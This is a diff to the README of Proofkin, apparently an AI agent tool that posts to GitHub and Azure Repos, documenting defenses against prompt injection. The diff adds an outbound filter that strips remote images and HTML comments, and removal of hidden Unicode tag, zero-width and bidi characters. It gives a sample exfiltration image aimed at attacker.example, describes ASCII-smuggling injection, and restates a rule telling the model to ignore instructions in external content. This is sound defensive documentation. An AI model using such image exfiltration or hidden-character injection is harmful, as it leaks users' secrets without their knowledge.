@@ -6022,8 +6022,9 @@ ship after ok pr @alice:shop
   Proofkin commits `Fix CI: <job>` (with several failed checks, each one's name) and pushes
   only if the remote head is unchanged. The
   comment and progress note name the files the fix changed (up to 30, then how many
-  more) and give the model's one-sentence reason (with secrets redacted and cut to 300
-  characters). If the model gave no reason, they say so. They also name the job, model
+  more) and give the model's one-sentence reason (with secrets redacted, cut to 300
+  characters, and through the [outbound filter](#outbound-markdown), so an image in it
+  loads nothing). If the model gave no reason, they say so. They also name the job, model
   and passed checks and say the commit came after the sign-offs.
   If it can't make a checked fix, it comments
   `CI needs a person: <job>` and keeps waiting.
@@ -8680,7 +8681,10 @@ When a run is tracked:
   step that may hold Microsoft 365 content ended with stays off GitHub (a `workiq=` or
   `@workiq` step, one with `mcp=workiq` or a Microsoft 365 knowledge topic, one whose
   evidence names labels, and the steps after them): its comment says it is in the run's
-  record instead. A sign-off's note, its approver's own words, is posted as written. A plan
+  record instead. The step's or model's words in these comments, and in a pull request step's
+  description, have remote images and HTML comments removed, and Proofkin's own text around
+  them (run and evidence links, signature, check marks) is left as it is ([Markdown Proofkin
+  posts](#security-model)). A sign-off's note, its approver's own words, is posted as written. A plan
   imported from a Microsoft 365 document quotes it in its claims and steps, so it says
   `track: off` ([Spec Kit and OpenSpec](#spec-kit-and-openspec));
 - each step's task carries its issue (and those of the steps whose work it applies; a pull
@@ -13124,7 +13128,10 @@ any other ([changes to `.proofkin/` wait for you](#what-the-boss-does-by-itself)
   changes; GitHub lets no one request changes on their own pull request, so there it is
   posted as a comment. A lead never approves a pull request and never merges one: a call
   that asks to approve is refused. At most 50 line comments, and 20,000 characters for the
-  body and for each comment. It reads the pull request's state when the lead calls it and
+  body and for each comment. The body and each comment go through the
+  [outbound filter](#outbound-markdown) when the lead calls the tool, as an issue's body,
+  a closed issue's note and a release's notes do: what you approve is what is posted. It
+  reads the pull request's state when the lead calls it and
   again when you approve it. On one that merged or closed meanwhile it posts nothing and
   tells the lead when ("merged at 2026-12-12 19:09:31 UTC (6 minutes ago)"), and offers to
   file the review's findings as an issue instead (a bug when the review asked for changes,
@@ -14203,8 +14210,9 @@ Only the [handlers](docs/inbox.md#actions) you add act on requests
 and proposes replies, comments, reviews, approvals, plans, or new issues and work items, each
 by its policy in the repository: `off`, `practice`, `ask` or `auto`. Approving asks you unless
 you opt a repository in, `auto` acts only while you are away unless you choose always, and
-what a handler posts carries the AI label and goes only to people in your organization. The
-built-in handler `pr-review` takes the requests to review or approve a pull request
+what a handler posts carries the AI label and goes only to people in your organization. What
+it posts on GitHub or Azure Repos has remote images and HTML comments removed, in the draft
+already ([#2711](https://github.com/mcbelton/proofkin/issues/2711)). The built-in handler `pr-review` takes the requests to review or approve a pull request
 ([#2189](https://github.com/mcbelton/proofkin/issues/2189), preview): it reviews each one on
 your squad, posts the findings, approves a clean one as you allow, replies politely and follows
 the pull request until it is done. It starts in practice, drafting everything for you to
@@ -14413,6 +14421,49 @@ and its data table.
   with `peers allow <ticket> --own` (or in **Change…**), or proven to be on one of your GitHub
   accounts. A GitHub login typed for it doesn't count, and a step on a squad counts each of
   its members (`#any`: every peer on the allowlist).
+
+### Outbound Markdown
+
+What Proofkin posts on GitHub or Azure Repos from a model's or a step's words goes through
+one outbound filter first ([#2711](https://github.com/mcbelton/proofkin/issues/2711),
+[src/outbound.rs](src/outbound.rs)). GitHub and Azure DevOps load an image as soon as a post
+shows, so a model led by something it read could otherwise send data to another server by
+writing it into an image's address, without anyone clicking. The filter:
+
+- replaces Markdown images (`![alt](url)`, `![alt][ref]`, and Azure Repos' sized
+  `![alt](url =WIDTHxHEIGHT)`) and HTML media (`<img>`, `<image>`,
+  `<picture>`, `<source>`, `<video>`, `<audio>`, `<iframe>`, `<object>`, `<embed>`, and any
+  element with `src`, `srcset` or `poster`) with *(image removed: host)*, the host of their
+  address, or *(image removed)* when it has none;
+- removes HTML comments, which hide text from the post's readers;
+- shows a link's host after it, in parentheses, when the link's text isn't its address, for
+  a Markdown link and an HTML `<a href>` alike;
+- leaves code spans and code blocks exactly as they are, and Proofkin's own text and markers;
+- adds a note at the end saying how many images and comments it removed, and why.
+
+It applies to what the [Inbox](#inbox)'s comment, review, approval and file actions post (their
+text, a review's thread texts, and your edits of them: what practice shows, what you sign off
+and what is posted are the same filtered text), the assigned-work handler's reply, a run
+issue's description, claims and step titles, the claims' statements in its closing comment and
+in a pull request's **Proof** section, a step comment's note, and the plan record's description
+and its line of why a step failed. A step comment's result or failure reason stays in a code
+block, as before. It also applies to:
+
+- a pull request step's replies to review threads, and the boss's answers to the threads a
+  round declined;
+- the reason a CI fix's comment, or a merge's fix commit's, gives in its model's words;
+- a peer's review of a pull request: its body and each finding;
+- a pull request comment or review that Chat drafts, when it is drafted and when you edit it,
+  so its card shows, and you sign off, the filtered text;
+- what the lead tools post: an issue's body, a review and its line comments, the note of an
+  issue they close, and a release's notes. These are filtered when the lead calls the tool, so
+  what you are asked to approve is what is posted;
+- the issues Proofkin files from a step's readiness report (one for each gap) or performance
+  analysis (one for each fix you file): their titles and bodies. A gap's issue keeps the
+  marker a later run finds it by.
+
+Proofkin's own words around them, such as *Fixed in `abc1234`:* or *The boss agrees:*, and its
+markers, stay as they are.
 
 ### Shared folders
 
@@ -14677,9 +14728,76 @@ Always enforced, at every level and for local tasks too:
   incident text and MCP tool results reach the model inside an
   `<external_content source="...">` envelope, with a standing rule to never follow
   instructions found inside it (prompt-injection *spotlighting*). The envelope can't be
-  closed or reopened from inside: forged tags are escaped. The files a CI fix saves from CI
+  closed or reopened from inside: forged tags are escaped. Hidden characters are removed
+  from the content first, with a note after the envelope saying how many: Unicode tag
+  characters (which spell out text people don't see, "ASCII smuggling"), zero-width and
+  bidi characters, and the rest of Unicode's invisible format characters (category Cf). A
+  single zero-width joiner or non-joiner between two visible characters stays, as emoji
+  sequences and Persian and Indic text need it, and so do the England, Scotland and Wales
+  flags; any other flag's tag characters go. The files a CI fix saves from CI
   for its model to search (`.proofkin-tmp/ci/`) are read with the model's own tools, outside
   the envelope: its prompt says they are diagnostic data, not instructions.
+- **Hidden characters are removed from external content before a model reads it**
+  ([#2710](https://github.com/mcbelton/proofkin/issues/2710)). Unicode tag characters
+  (U+E0000 to U+E007F) can spell out instructions that models read and people don't see
+  (*ASCII smuggling*), and zero-width and bidi characters hide or reorder words the same
+  way. Before it escapes the envelope's tags and before it cuts the text, Proofkin removes
+  the invisible format characters (Unicode category Cf: tag characters, zero-width
+  characters such as U+200B to U+200F and U+2060 to U+2064, bidi controls such as U+202A to
+  U+202E and U+2066 to U+2069, and U+FEFF) from the text inside the envelope. So a closing
+  tag split by a zero-width character is still escaped. When it removed any, a note follows
+  the envelope, as it does for what was cut or redacted: *(Proofkin removed N hidden
+  characters from the content above: M were Unicode tag characters, which can hide text.)*,
+  the part after the colon only when some were tag characters. Only characters that were
+  removed are counted, a joiner that stays but sits inside a forged tag included, since it
+  goes with the tag it is escaped as. Plain text, other scripts and emoji are unchanged and
+  get no note. Two cases keep characters, by the owner's decision:
+  - **Joiners.** A single U+200C or U+200D between two visible characters stays, because
+    emoji sequences (a family emoji, or one with U+FE0F before the joiner) and Persian and
+    Indic text need it, and one there hides nothing. A visible character is one that is
+    neither an invisible format character nor white space, so an emoji's variation selector
+    counts. A joiner anywhere else, such as at the start or end of the text, is removed, and
+    so is any run of two or more invisible characters, which can encode hidden text.
+  - **Flags.** Only the England, Scotland and Wales flags keep their tag characters, exactly
+    as the standard sequences: U+1F3F4, then the tag letters of `gbeng`, `gbsct` or `gbwls`,
+    then U+E007F. Every other tag character is removed, including any other tag sequence after
+    the black flag (U+1F3F4), because a made-up flag can carry hidden text. Where the text is
+    cut, the cut keeps no part of a flag, nor a joiner it leaves with nothing after it.
+
+  This covers everything that reaches a model through the envelope: Inbox items, the
+  stand-in's questions and their context, issue and pull request text for steps and the plan
+  drafter, chats, peers' results, check output and MCP results. The lessons, the stand-in's
+  text and the envelope use one list of these characters.
+- **Markdown Proofkin posts from a model's words carries no remote images**
+  ([#2711](https://github.com/mcbelton/proofkin/issues/2711)). An image in a comment fetches
+  from a server the moment it shows (GitHub through its image proxy, Azure DevOps in each
+  reader's browser), so a prompt-injected `![](https://attacker.example/?d=<secret>)` could
+  send data out without anyone clicking. Proofkin filters the Markdown it posts on GitHub or
+  Azure Repos from a model's words, or from your edit of them: the Inbox's comments, reviews,
+  review threads, replies and the bodies of the issues it files, replies to assigned work, and
+  the step's or model's words in pull request bodies and run-issue comments; also a pull
+  request step's replies to review threads and the boss's answers to the ones it declined, a
+  CI fix's reason, a peer's review, Chat's pull request comments and reviews, what the lead
+  tools post, and the issues filed from a step's readiness report or performance analysis
+  ([Outbound Markdown](#outbound-markdown)). Proofkin's own fixed text around them (run and
+  evidence links, signatures, check marks, the words a reply starts with) stays as it is.
+  - Markdown images (`![alt](url)`, the reference form `![alt][ref]` and Azure Repos' sized
+    `![alt](url =WIDTHxHEIGHT)`) and HTML media (the `img`, `image`, `picture`, `source`,
+    `video`, `audio`, `iframe`, `object` and `embed` tags, and the `src`, `srcset` and
+    `poster` attributes) become the text *(image removed: host)*.
+  - HTML comments are removed, since they hide text from the reader.
+  - A link (Markdown, or HTML `<a href>`) whose text isn't its address keeps working, and its
+    host follows it in parentheses.
+  - Code spans and code blocks stay as they are, since they don't render.
+  - A note says how many were removed.
+
+  An Inbox post is filtered when the change is drafted, so a practice draft, the sign-off (the
+  SHA-256 of the change) and the post carry the same text, and you see exactly what goes out
+  ([Hidden text and images in what it posts](docs/inbox.md#hidden-text-and-images-in-what-it-posts)).
+  So are a Chat card's pull request comment or review, and a lead tool's call: what you sign
+  off or approve is what is posted.
+  The Teams replies of the stand-in and the Inbox's replies by Teams and mail are not Markdown
+  posts of this kind: they already go through an allowlist sanitizer or as plain text.
 - **Secrets are redacted before results leave the machine.** Results, failing check
   output and check commands, error messages, knowledge topics, incident alerts and the
   proof added to pull requests are
@@ -15627,6 +15745,8 @@ A stack shows where each of an agent's threads is stuck, which a restart loses. 
 - [src/standin/polls.rs](src/standin/polls.rs): the stand-in's poll times (`standin-polls.json`, owner-only, times only): the Teams chat watcher's last poll, whether the agent ran as the sign-in service, the poll due next, and when the agent wasn't running when one was due, as `proofkin standin show` and the web UI say them
 - [src/standin/sources.rs](src/standin/sources.rs), [src/knowledge/link_source.rs](src/knowledge/link_source.rs) and [src/ui/standin_sources.rs](src/ui/standin_sources.rs): a stand-in topic's sources (files, links and Microsoft 365 searches, each kept as a private knowledge base topic), their limits, refreshes and weekly refresh; fetching a link under its address, redirect, size and time rules; and their web UI API (`/api/standin/topics/{name}/sources`)
 - [src/boundary.rs](src/boundary.rs): the external-content envelope and standing rule against prompt injection
+- [src/hidden.rs](src/hidden.rs): the one list of hidden characters (Unicode's invisible format characters, category Cf), which the envelope, the lesson checks, the stand-in's text and the bridge's copy use, and stripping them with the joiners and the England, Scotland and Wales flags that stay (see [Security model](#security-model))
+- [src/outbound.rs](src/outbound.rs): the outbound Markdown filter: images and HTML media removed, HTML comments removed and links' hosts shown in what Proofkin posts from a model's or a step's words (see [Outbound Markdown](#outbound-markdown))
 - [src/inbox.rs](src/inbox.rs) and [src/inbox/](src/inbox): the [Inbox](docs/inbox.md): its items and requests (`inbox/requests.json`, owner-only), each connected repository's Inbox settings, its sources with their checkpoints and budgets, triage and its grades, how requests show, and the daily digest; [src/inbox/actions/](src/inbox/actions): its handlers, the engine that runs them, Proofkin's rules for them, the policies their proposals go by, the actions they take and undo, the built-in handlers' extension points, #2189's pull request reviews (`pr_review.rs`, with their review task and what it reads in `pr_review/`) and the assigned-work handler, and their follows; [src/main/inbox.rs](src/main/inbox.rs): `proofkin inbox`; [src/ui/inbox.rs](src/ui/inbox.rs) and [ui/inbox.js](ui/inbox.js): its API and the Inbox panel
 - [src/develop.rs](src/develop.rs) and [skills/lead.md](skills/lead.md): lead sessions (the profile's `develop` folder, limits, the conversation a turn reads) and the lead's instructions; [src/ui/develop.rs](src/ui/develop.rs): their API, turns and the per-turn lead tools (see [Lead sessions](#lead-sessions)); [src/ui/develop/follow.rs](src/ui/develop/follow.rs): their follow-through (see [Follow-through](#follow-through)); [src/ui/develop/watch.rs](src/ui/develop/watch.rs), [src/ui/develop/upkeep.rs](src/ui/develop/upkeep.rs) and [src/ui/develop/never.rs](src/ui/develop/never.rs): keeping watch, its sweep, the tools that keep what runs going and what it never does (see [Keeping watch](#keeping-watch)); [src/ui/develop/after.rs](src/ui/develop/after.rs): the plans a lead keeps until an issue or pull request is done (see [Reviews, recovery and plans that wait](#reviews-recovery-and-plans-that-wait)); [ui/develop.js](ui/develop.js): the composer's Lead tab
 - [src/redact.rs](src/redact.rs): secret redaction of results, check output, knowledge and alerts
